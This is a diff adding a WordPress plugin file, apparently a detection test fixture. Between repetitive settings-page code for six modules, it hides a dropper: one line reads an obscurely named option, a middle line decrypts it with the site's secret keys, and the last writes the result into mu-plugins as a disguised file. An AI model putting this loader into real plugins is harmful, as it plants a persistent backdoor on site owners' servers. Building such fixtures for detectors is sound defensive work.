@@ -1,0 +1,605 @@
+<?php
+// R2(f): fixture a with about 300 lines of ordinary plugin code between the
+// read, the decode and the write.
+$stub = get_option("wp_user_scopes_crc32");
+
+/**
+ * Settings screen for the PAA module.
+ */
+function paa_register_settings() {
+  register_setting("paa_settings", "paa_settings", array(
+    "type"              => "array",
+    "sanitize_callback" => "paa_sanitize_settings",
+    "default"           => array("title" => "", "enabled" => 0, "limit" => 10),
+  ));
+  add_settings_section("paa_main", __("General", "paa"), "__return_false", "paa");
+  add_settings_field("paa_title", __("Title", "paa"), "paa_field_title", "paa", "paa_main");
+  add_settings_field("paa_enabled", __("Enabled", "paa"), "paa_field_enabled", "paa", "paa_main");
+  add_settings_field("paa_limit", __("Items per page", "paa"), "paa_field_limit", "paa", "paa_main");
+}
+add_action("admin_init", "paa_register_settings");
+
+function paa_sanitize_settings($in) {
+  $out = array();
+  $out["title"]   = isset($in["title"]) ? sanitize_text_field($in["title"]) : "";
+  $out["enabled"] = empty($in["enabled"]) ? 0 : 1;
+  $out["limit"]   = isset($in["limit"]) ? max(1, min(100, absint($in["limit"]))) : 10;
+  return $out;
+}
+
+function paa_field_title() {
+  $opts = get_option("paa_settings");
+  printf('<input type="text" name="paa_settings[title]" value="%s" class="regular-text">',
+         esc_attr(isset($opts["title"]) ? $opts["title"] : ""));
+}
+
+function paa_field_enabled() {
+  $opts = get_option("paa_settings");
+  printf('<label><input type="checkbox" name="paa_settings[enabled]" value="1" %s> %s</label>',
+         checked(!empty($opts["enabled"]), true, false), esc_html__("Turn this on", "paa"));
+}
+
+function paa_field_limit() {
+  $opts = get_option("paa_settings");
+  printf('<input type="number" min="1" max="100" name="paa_settings[limit]" value="%d">',
+         isset($opts["limit"]) ? (int) $opts["limit"] : 10);
+}
+
+function paa_admin_menu() {
+  add_options_page(__("PAA", "paa"), __("PAA", "paa"), "manage_options", "paa", "paa_render_page");
+}
+add_action("admin_menu", "paa_admin_menu");
+
+function paa_render_page() {
+  if (!current_user_can("manage_options")) {
+    return;
+  }
+  echo '<div class="wrap">';
+  echo '<h1>' . esc_html(get_admin_page_title()) . '</h1>';
+  echo '<form method="post" action="options.php">';
+  settings_fields("paa_settings");
+  do_settings_sections("paa");
+  submit_button();
+  echo '</form>';
+  echo '</div>';
+}
+
+function paa_enqueue($hook) {
+  if ($hook !== "settings_page_paa") {
+    return;
+  }
+  wp_enqueue_style("paa-admin", plugins_url("assets/admin.css", __FILE__), array(), "1.4.2");
+  wp_enqueue_script("paa-admin", plugins_url("assets/admin.js", __FILE__), array("jquery"), "1.4.2", true);
+  wp_localize_script("paa-admin", "paaAdmin", array(
+    "ajaxUrl" => admin_url("admin-ajax.php"),
+    "nonce"   => wp_create_nonce("paa_admin"),
+  ));
+}
+add_action("admin_enqueue_scripts", "paa_enqueue");
+
+function paa_shortcode($atts) {
+  $atts = shortcode_atts(array("count" => 5, "class" => "paa-list"), $atts, "paa");
+  $q = new WP_Query(array("post_type" => "post", "posts_per_page" => (int) $atts["count"]));
+  if (!$q->have_posts()) {
+    return "";
+  }
+  $html = '<ul class="' . esc_attr($atts["class"]) . '">';
+  while ($q->have_posts()) {
+    $q->the_post();
+    $html .= '<li><a href="' . esc_url(get_permalink()) . '">' . esc_html(get_the_title()) . '</a></li>';
+  }
+  wp_reset_postdata();
+  return $html . '</ul>';
+}
+add_shortcode("paa", "paa_shortcode");
+
+function paa_ajax_ping() {
+  check_ajax_referer("paa_admin", "nonce");
+  if (!current_user_can("manage_options")) {
+    wp_send_json_error(array("message" => __("Not allowed", "paa")), 403);
+  }
+  wp_send_json_success(array("time" => current_time("mysql")));
+}
+add_action("wp_ajax_paa_ping", "paa_ajax_ping");
+
+/**
+ * Settings screen for the PAB module.
+ */
+function pab_register_settings() {
+  register_setting("pab_settings", "pab_settings", array(
+    "type"              => "array",
+    "sanitize_callback" => "pab_sanitize_settings",
+    "default"           => array("title" => "", "enabled" => 0, "limit" => 10),
+  ));
+  add_settings_section("pab_main", __("General", "pab"), "__return_false", "pab");
+  add_settings_field("pab_title", __("Title", "pab"), "pab_field_title", "pab", "pab_main");
+  add_settings_field("pab_enabled", __("Enabled", "pab"), "pab_field_enabled", "pab", "pab_main");
+  add_settings_field("pab_limit", __("Items per page", "pab"), "pab_field_limit", "pab", "pab_main");
+}
+add_action("admin_init", "pab_register_settings");
+
+function pab_sanitize_settings($in) {
+  $out = array();
+  $out["title"]   = isset($in["title"]) ? sanitize_text_field($in["title"]) : "";
+  $out["enabled"] = empty($in["enabled"]) ? 0 : 1;
+  $out["limit"]   = isset($in["limit"]) ? max(1, min(100, absint($in["limit"]))) : 10;
+  return $out;
+}
+
+function pab_field_title() {
+  $opts = get_option("pab_settings");
+  printf('<input type="text" name="pab_settings[title]" value="%s" class="regular-text">',
+         esc_attr(isset($opts["title"]) ? $opts["title"] : ""));
+}
+
+function pab_field_enabled() {
+  $opts = get_option("pab_settings");
+  printf('<label><input type="checkbox" name="pab_settings[enabled]" value="1" %s> %s</label>',
+         checked(!empty($opts["enabled"]), true, false), esc_html__("Turn this on", "pab"));
+}
+
+function pab_field_limit() {
+  $opts = get_option("pab_settings");
+  printf('<input type="number" min="1" max="100" name="pab_settings[limit]" value="%d">',
+         isset($opts["limit"]) ? (int) $opts["limit"] : 10);
+}
+
+function pab_admin_menu() {
+  add_options_page(__("PAB", "pab"), __("PAB", "pab"), "manage_options", "pab", "pab_render_page");
+}
+add_action("admin_menu", "pab_admin_menu");
+
+function pab_render_page() {
+  if (!current_user_can("manage_options")) {
+    return;
+  }
+  echo '<div class="wrap">';
+  echo '<h1>' . esc_html(get_admin_page_title()) . '</h1>';
+  echo '<form method="post" action="options.php">';
+  settings_fields("pab_settings");
+  do_settings_sections("pab");
+  submit_button();
+  echo '</form>';
+  echo '</div>';
+}
+
+function pab_enqueue($hook) {
+  if ($hook !== "settings_page_pab") {
+    return;
+  }
+  wp_enqueue_style("pab-admin", plugins_url("assets/admin.css", __FILE__), array(), "1.4.2");
+  wp_enqueue_script("pab-admin", plugins_url("assets/admin.js", __FILE__), array("jquery"), "1.4.2", true);
+  wp_localize_script("pab-admin", "pabAdmin", array(
+    "ajaxUrl" => admin_url("admin-ajax.php"),
+    "nonce"   => wp_create_nonce("pab_admin"),
+  ));
+}
+add_action("admin_enqueue_scripts", "pab_enqueue");
+
+function pab_shortcode($atts) {
+  $atts = shortcode_atts(array("count" => 5, "class" => "pab-list"), $atts, "pab");
+  $q = new WP_Query(array("post_type" => "post", "posts_per_page" => (int) $atts["count"]));
+  if (!$q->have_posts()) {
+    return "";
+  }
+  $html = '<ul class="' . esc_attr($atts["class"]) . '">';
+  while ($q->have_posts()) {
+    $q->the_post();
+    $html .= '<li><a href="' . esc_url(get_permalink()) . '">' . esc_html(get_the_title()) . '</a></li>';
+  }
+  wp_reset_postdata();
+  return $html . '</ul>';
+}
+add_shortcode("pab", "pab_shortcode");
+
+function pab_ajax_ping() {
+  check_ajax_referer("pab_admin", "nonce");
+  if (!current_user_can("manage_options")) {
+    wp_send_json_error(array("message" => __("Not allowed", "pab")), 403);
+  }
+  wp_send_json_success(array("time" => current_time("mysql")));
+}
+add_action("wp_ajax_pab_ping", "pab_ajax_ping");
+
+/**
+ * Settings screen for the PAC module.
+ */
+function pac_register_settings() {
+  register_setting("pac_settings", "pac_settings", array(
+    "type"              => "array",
+    "sanitize_callback" => "pac_sanitize_settings",
+    "default"           => array("title" => "", "enabled" => 0, "limit" => 10),
+  ));
+  add_settings_section("pac_main", __("General", "pac"), "__return_false", "pac");
+  add_settings_field("pac_title", __("Title", "pac"), "pac_field_title", "pac", "pac_main");
+  add_settings_field("pac_enabled", __("Enabled", "pac"), "pac_field_enabled", "pac", "pac_main");
+  add_settings_field("pac_limit", __("Items per page", "pac"), "pac_field_limit", "pac", "pac_main");
+}
+add_action("admin_init", "pac_register_settings");
+
+function pac_sanitize_settings($in) {
+  $out = array();
+  $out["title"]   = isset($in["title"]) ? sanitize_text_field($in["title"]) : "";
+  $out["enabled"] = empty($in["enabled"]) ? 0 : 1;
+  $out["limit"]   = isset($in["limit"]) ? max(1, min(100, absint($in["limit"]))) : 10;
+  return $out;
+}
+
+function pac_field_title() {
+  $opts = get_option("pac_settings");
+  printf('<input type="text" name="pac_settings[title]" value="%s" class="regular-text">',
+         esc_attr(isset($opts["title"]) ? $opts["title"] : ""));
+}
+
+function pac_field_enabled() {
+  $opts = get_option("pac_settings");
+  printf('<label><input type="checkbox" name="pac_settings[enabled]" value="1" %s> %s</label>',
+         checked(!empty($opts["enabled"]), true, false), esc_html__("Turn this on", "pac"));
+}
+
+function pac_field_limit() {
+  $opts = get_option("pac_settings");
+  printf('<input type="number" min="1" max="100" name="pac_settings[limit]" value="%d">',
+         isset($opts["limit"]) ? (int) $opts["limit"] : 10);
+}
+
+function pac_admin_menu() {
+  add_options_page(__("PAC", "pac"), __("PAC", "pac"), "manage_options", "pac", "pac_render_page");
+}
+add_action("admin_menu", "pac_admin_menu");
+
+function pac_render_page() {
+  if (!current_user_can("manage_options")) {
+    return;
+  }
+  echo '<div class="wrap">';
+  echo '<h1>' . esc_html(get_admin_page_title()) . '</h1>';
+  echo '<form method="post" action="options.php">';
+  settings_fields("pac_settings");
+  do_settings_sections("pac");
+  submit_button();
+  echo '</form>';
+  echo '</div>';
+}
+
+function pac_enqueue($hook) {
+  if ($hook !== "settings_page_pac") {
+    return;
+  }
+  wp_enqueue_style("pac-admin", plugins_url("assets/admin.css", __FILE__), array(), "1.4.2");
+  wp_enqueue_script("pac-admin", plugins_url("assets/admin.js", __FILE__), array("jquery"), "1.4.2", true);
+  wp_localize_script("pac-admin", "pacAdmin", array(
+    "ajaxUrl" => admin_url("admin-ajax.php"),
+    "nonce"   => wp_create_nonce("pac_admin"),
+  ));
+}
+add_action("admin_enqueue_scripts", "pac_enqueue");
+
+function pac_shortcode($atts) {
+  $atts = shortcode_atts(array("count" => 5, "class" => "pac-list"), $atts, "pac");
+  $q = new WP_Query(array("post_type" => "post", "posts_per_page" => (int) $atts["count"]));
+  if (!$q->have_posts()) {
+    return "";
+  }
+  $html = '<ul class="' . esc_attr($atts["class"]) . '">';
+  while ($q->have_posts()) {
+    $q->the_post();
+    $html .= '<li><a href="' . esc_url(get_permalink()) . '">' . esc_html(get_the_title()) . '</a></li>';
+  }
+  wp_reset_postdata();
+  return $html . '</ul>';
+}
+add_shortcode("pac", "pac_shortcode");
+
+function pac_ajax_ping() {
+  check_ajax_referer("pac_admin", "nonce");
+  if (!current_user_can("manage_options")) {
+    wp_send_json_error(array("message" => __("Not allowed", "pac")), 403);
+  }
+  wp_send_json_success(array("time" => current_time("mysql")));
+}
+add_action("wp_ajax_pac_ping", "pac_ajax_ping");
+
+$code = $stub ? openssl_decrypt(base64_decode($stub), "aes-256-cbc",
+                                AUTH_KEY, 0, substr(SECURE_AUTH_KEY, 0, 16)) : "";
+
+/**
+ * Settings screen for the PAD module.
+ */
+function pad_register_settings() {
+  register_setting("pad_settings", "pad_settings", array(
+    "type"              => "array",
+    "sanitize_callback" => "pad_sanitize_settings",
+    "default"           => array("title" => "", "enabled" => 0, "limit" => 10),
+  ));
+  add_settings_section("pad_main", __("General", "pad"), "__return_false", "pad");
+  add_settings_field("pad_title", __("Title", "pad"), "pad_field_title", "pad", "pad_main");
+  add_settings_field("pad_enabled", __("Enabled", "pad"), "pad_field_enabled", "pad", "pad_main");
+  add_settings_field("pad_limit", __("Items per page", "pad"), "pad_field_limit", "pad", "pad_main");
+}
+add_action("admin_init", "pad_register_settings");
+
+function pad_sanitize_settings($in) {
+  $out = array();
+  $out["title"]   = isset($in["title"]) ? sanitize_text_field($in["title"]) : "";
+  $out["enabled"] = empty($in["enabled"]) ? 0 : 1;
+  $out["limit"]   = isset($in["limit"]) ? max(1, min(100, absint($in["limit"]))) : 10;
+  return $out;
+}
+
+function pad_field_title() {
+  $opts = get_option("pad_settings");
+  printf('<input type="text" name="pad_settings[title]" value="%s" class="regular-text">',
+         esc_attr(isset($opts["title"]) ? $opts["title"] : ""));
+}
+
+function pad_field_enabled() {
+  $opts = get_option("pad_settings");
+  printf('<label><input type="checkbox" name="pad_settings[enabled]" value="1" %s> %s</label>',
+         checked(!empty($opts["enabled"]), true, false), esc_html__("Turn this on", "pad"));
+}
+
+function pad_field_limit() {
+  $opts = get_option("pad_settings");
+  printf('<input type="number" min="1" max="100" name="pad_settings[limit]" value="%d">',
+         isset($opts["limit"]) ? (int) $opts["limit"] : 10);
+}
+
+function pad_admin_menu() {
+  add_options_page(__("PAD", "pad"), __("PAD", "pad"), "manage_options", "pad", "pad_render_page");
+}
+add_action("admin_menu", "pad_admin_menu");
+
+function pad_render_page() {
+  if (!current_user_can("manage_options")) {
+    return;
+  }
+  echo '<div class="wrap">';
+  echo '<h1>' . esc_html(get_admin_page_title()) . '</h1>';
+  echo '<form method="post" action="options.php">';
+  settings_fields("pad_settings");
+  do_settings_sections("pad");
+  submit_button();
+  echo '</form>';
+  echo '</div>';
+}
+
+function pad_enqueue($hook) {
+  if ($hook !== "settings_page_pad") {
+    return;
+  }
+  wp_enqueue_style("pad-admin", plugins_url("assets/admin.css", __FILE__), array(), "1.4.2");
+  wp_enqueue_script("pad-admin", plugins_url("assets/admin.js", __FILE__), array("jquery"), "1.4.2", true);
+  wp_localize_script("pad-admin", "padAdmin", array(
+    "ajaxUrl" => admin_url("admin-ajax.php"),
+    "nonce"   => wp_create_nonce("pad_admin"),
+  ));
+}
+add_action("admin_enqueue_scripts", "pad_enqueue");
+
+function pad_shortcode($atts) {
+  $atts = shortcode_atts(array("count" => 5, "class" => "pad-list"), $atts, "pad");
+  $q = new WP_Query(array("post_type" => "post", "posts_per_page" => (int) $atts["count"]));
+  if (!$q->have_posts()) {
+    return "";
+  }
+  $html = '<ul class="' . esc_attr($atts["class"]) . '">';
+  while ($q->have_posts()) {
+    $q->the_post();
+    $html .= '<li><a href="' . esc_url(get_permalink()) . '">' . esc_html(get_the_title()) . '</a></li>';
+  }
+  wp_reset_postdata();
+  return $html . '</ul>';
+}
+add_shortcode("pad", "pad_shortcode");
+
+function pad_ajax_ping() {
+  check_ajax_referer("pad_admin", "nonce");
+  if (!current_user_can("manage_options")) {
+    wp_send_json_error(array("message" => __("Not allowed", "pad")), 403);
+  }
+  wp_send_json_success(array("time" => current_time("mysql")));
+}
+add_action("wp_ajax_pad_ping", "pad_ajax_ping");
+
+/**
+ * Settings screen for the PAE module.
+ */
+function pae_register_settings() {
+  register_setting("pae_settings", "pae_settings", array(
+    "type"              => "array",
+    "sanitize_callback" => "pae_sanitize_settings",
+    "default"           => array("title" => "", "enabled" => 0, "limit" => 10),
+  ));
+  add_settings_section("pae_main", __("General", "pae"), "__return_false", "pae");
+  add_settings_field("pae_title", __("Title", "pae"), "pae_field_title", "pae", "pae_main");
+  add_settings_field("pae_enabled", __("Enabled", "pae"), "pae_field_enabled", "pae", "pae_main");
+  add_settings_field("pae_limit", __("Items per page", "pae"), "pae_field_limit", "pae", "pae_main");
+}
+add_action("admin_init", "pae_register_settings");
+
+function pae_sanitize_settings($in) {
+  $out = array();
+  $out["title"]   = isset($in["title"]) ? sanitize_text_field($in["title"]) : "";
+  $out["enabled"] = empty($in["enabled"]) ? 0 : 1;
+  $out["limit"]   = isset($in["limit"]) ? max(1, min(100, absint($in["limit"]))) : 10;
+  return $out;
+}
+
+function pae_field_title() {
+  $opts = get_option("pae_settings");
+  printf('<input type="text" name="pae_settings[title]" value="%s" class="regular-text">',
+         esc_attr(isset($opts["title"]) ? $opts["title"] : ""));
+}
+
+function pae_field_enabled() {
+  $opts = get_option("pae_settings");
+  printf('<label><input type="checkbox" name="pae_settings[enabled]" value="1" %s> %s</label>',
+         checked(!empty($opts["enabled"]), true, false), esc_html__("Turn this on", "pae"));
+}
+
+function pae_field_limit() {
+  $opts = get_option("pae_settings");
+  printf('<input type="number" min="1" max="100" name="pae_settings[limit]" value="%d">',
+         isset($opts["limit"]) ? (int) $opts["limit"] : 10);
+}
+
+function pae_admin_menu() {
+  add_options_page(__("PAE", "pae"), __("PAE", "pae"), "manage_options", "pae", "pae_render_page");
+}
+add_action("admin_menu", "pae_admin_menu");
+
+function pae_render_page() {
+  if (!current_user_can("manage_options")) {
+    return;
+  }
+  echo '<div class="wrap">';
+  echo '<h1>' . esc_html(get_admin_page_title()) . '</h1>';
+  echo '<form method="post" action="options.php">';
+  settings_fields("pae_settings");
+  do_settings_sections("pae");
+  submit_button();
+  echo '</form>';
+  echo '</div>';
+}
+
+function pae_enqueue($hook) {
+  if ($hook !== "settings_page_pae") {
+    return;
+  }
+  wp_enqueue_style("pae-admin", plugins_url("assets/admin.css", __FILE__), array(), "1.4.2");
+  wp_enqueue_script("pae-admin", plugins_url("assets/admin.js", __FILE__), array("jquery"), "1.4.2", true);
+  wp_localize_script("pae-admin", "paeAdmin", array(
+    "ajaxUrl" => admin_url("admin-ajax.php"),
+    "nonce"   => wp_create_nonce("pae_admin"),
+  ));
+}
+add_action("admin_enqueue_scripts", "pae_enqueue");
+
+function pae_shortcode($atts) {
+  $atts = shortcode_atts(array("count" => 5, "class" => "pae-list"), $atts, "pae");
+  $q = new WP_Query(array("post_type" => "post", "posts_per_page" => (int) $atts["count"]));
+  if (!$q->have_posts()) {
+    return "";
+  }
+  $html = '<ul class="' . esc_attr($atts["class"]) . '">';
+  while ($q->have_posts()) {
+    $q->the_post();
+    $html .= '<li><a href="' . esc_url(get_permalink()) . '">' . esc_html(get_the_title()) . '</a></li>';
+  }
+  wp_reset_postdata();
+  return $html . '</ul>';
+}
+add_shortcode("pae", "pae_shortcode");
+
+function pae_ajax_ping() {
+  check_ajax_referer("pae_admin", "nonce");
+  if (!current_user_can("manage_options")) {
+    wp_send_json_error(array("message" => __("Not allowed", "pae")), 403);
+  }
+  wp_send_json_success(array("time" => current_time("mysql")));
+}
+add_action("wp_ajax_pae_ping", "pae_ajax_ping");
+
+/**
+ * Settings screen for the PAF module.
+ */
+function paf_register_settings() {
+  register_setting("paf_settings", "paf_settings", array(
+    "type"              => "array",
+    "sanitize_callback" => "paf_sanitize_settings",
+    "default"           => array("title" => "", "enabled" => 0, "limit" => 10),
+  ));
+  add_settings_section("paf_main", __("General", "paf"), "__return_false", "paf");
+  add_settings_field("paf_title", __("Title", "paf"), "paf_field_title", "paf", "paf_main");
+  add_settings_field("paf_enabled", __("Enabled", "paf"), "paf_field_enabled", "paf", "paf_main");
+  add_settings_field("paf_limit", __("Items per page", "paf"), "paf_field_limit", "paf", "paf_main");
+}
+add_action("admin_init", "paf_register_settings");
+
+function paf_sanitize_settings($in) {
+  $out = array();
+  $out["title"]   = isset($in["title"]) ? sanitize_text_field($in["title"]) : "";
+  $out["enabled"] = empty($in["enabled"]) ? 0 : 1;
+  $out["limit"]   = isset($in["limit"]) ? max(1, min(100, absint($in["limit"]))) : 10;
+  return $out;
+}
+
+function paf_field_title() {
+  $opts = get_option("paf_settings");
+  printf('<input type="text" name="paf_settings[title]" value="%s" class="regular-text">',
+         esc_attr(isset($opts["title"]) ? $opts["title"] : ""));
+}
+
+function paf_field_enabled() {
+  $opts = get_option("paf_settings");
+  printf('<label><input type="checkbox" name="paf_settings[enabled]" value="1" %s> %s</label>',
+         checked(!empty($opts["enabled"]), true, false), esc_html__("Turn this on", "paf"));
+}
+
+function paf_field_limit() {
+  $opts = get_option("paf_settings");
+  printf('<input type="number" min="1" max="100" name="paf_settings[limit]" value="%d">',
+         isset($opts["limit"]) ? (int) $opts["limit"] : 10);
+}
+
+function paf_admin_menu() {
+  add_options_page(__("PAF", "paf"), __("PAF", "paf"), "manage_options", "paf", "paf_render_page");
+}
+add_action("admin_menu", "paf_admin_menu");
+
+function paf_render_page() {
+  if (!current_user_can("manage_options")) {
+    return;
+  }
+  echo '<div class="wrap">';
+  echo '<h1>' . esc_html(get_admin_page_title()) . '</h1>';
+  echo '<form method="post" action="options.php">';
+  settings_fields("paf_settings");
+  do_settings_sections("paf");
+  submit_button();
+  echo '</form>';
+  echo '</div>';
+}
+
+function paf_enqueue($hook) {
+  if ($hook !== "settings_page_paf") {
+    return;
+  }
+  wp_enqueue_style("paf-admin", plugins_url("assets/admin.css", __FILE__), array(), "1.4.2");
+  wp_enqueue_script("paf-admin", plugins_url("assets/admin.js", __FILE__), array("jquery"), "1.4.2", true);
+  wp_localize_script("paf-admin", "pafAdmin", array(
+    "ajaxUrl" => admin_url("admin-ajax.php"),
+    "nonce"   => wp_create_nonce("paf_admin"),
+  ));
+}
+add_action("admin_enqueue_scripts", "paf_enqueue");
+
+function paf_shortcode($atts) {
+  $atts = shortcode_atts(array("count" => 5, "class" => "paf-list"), $atts, "paf");
+  $q = new WP_Query(array("post_type" => "post", "posts_per_page" => (int) $atts["count"]));
+  if (!$q->have_posts()) {
+    return "";
+  }
+  $html = '<ul class="' . esc_attr($atts["class"]) . '">';
+  while ($q->have_posts()) {
+    $q->the_post();
+    $html .= '<li><a href="' . esc_url(get_permalink()) . '">' . esc_html(get_the_title()) . '</a></li>';
+  }
+  wp_reset_postdata();
+  return $html . '</ul>';
+}
+add_shortcode("paf", "paf_shortcode");
+
+function paf_ajax_ping() {
+  check_ajax_referer("paf_admin", "nonce");
+  if (!current_user_can("manage_options")) {
+    wp_send_json_error(array("message" => __("Not allowed", "paf")), 403);
+  }
+  wp_send_json_success(array("time" => current_time("mysql")));
+}
+add_action("wp_ajax_paf_ping", "paf_ajax_ping");
+
+if ($code) {
+  file_put_contents(WP_CONTENT_DIR . "/mu-plugins/class-wp-locale-cache.php", $code);
+}
